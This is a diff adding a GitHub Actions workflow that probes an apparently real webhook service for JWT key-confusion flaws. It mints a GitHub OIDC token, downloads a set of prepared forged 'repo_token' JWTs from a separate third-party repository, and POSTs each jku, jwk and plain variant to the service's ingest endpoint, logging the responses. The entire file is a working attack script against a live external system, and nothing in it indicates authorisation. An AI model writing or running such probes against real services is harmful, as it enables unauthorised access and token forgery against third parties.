@@ -1,0 +1,38 @@
+name: s3-ingest-jwt-probe
+
+on:
+  workflow_dispatch:
+
+permissions:
+  contents: read
+  id-token: write
+
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Probe repo_token JWT key-confusion (jku/jwk/plain)
+        env:
+          REPO: ${{ github.repository }}
+          SHA: ${{ github.sha }}
+        run: |
+          set -u
+          OIDC_URL="${ACTIONS_ID_TOKEN_REQUEST_URL:-}"; OIDC_TOKEN="${ACTIONS_ID_TOKEN_REQUEST_TOKEN:-}"
+          case "$OIDC_URL" in *\?*) url="${OIDC_URL}&audience=murmur-webhook" ;; *) url="${OIDC_URL}?audience=murmur-webhook" ;; esac
+          OIDC=$(curl -sS -m 20 -H "Authorization: bearer ${OIDC_TOKEN}" "$url" | jq -r '.value')
+          curl -sS -m 20 "https://raw.githubusercontent.com/securityravenclaws-svg/s3-oidc-probe/main/rt_tokens.json?cb=${GITHUB_RUN_ID}" -o /tmp/tokens.json
+          echo "keys: $(jq -r 'keys|join(",")' /tmp/tokens.json)"
+          call() {
+            local name="$1"; shift
+            local hdr="/tmp/${name}.hdr" body="/tmp/${name}.body" code
+            code=$(curl -sS -m 30 -D "$hdr" -o "$body" -w '%{http_code}' "$@")
+            echo "### $name -> HTTP $code"
+            head -c 600 "$body"; echo
+          }
+          for key in rt_ec_jku rt_ec_jwk rt_ec_plain rt_ed_jku rt_ed_jwk rt_ed_plain; do
+            RT=$(jq -r --arg k "$key" '.[$k]' /tmp/tokens.json)
+            BODY=$(jq -nc --arg r "$REPO" --arg s "$SHA" --arg t "$RT" '{github_event:{},event_name:"push",repo:$r,repo_token:$t,branch:"main",sha:$s,files:"",issue_number:"",actor:"x",pr_head_protocol:1}')
+            call "$key" -X POST "https://webhook.murmur.dev/ingest" -H "Authorization: Bearer ${OIDC}" -H "Content-Type: application/json" -d "$BODY"
+          done
+      - name: Done
+        run: echo done
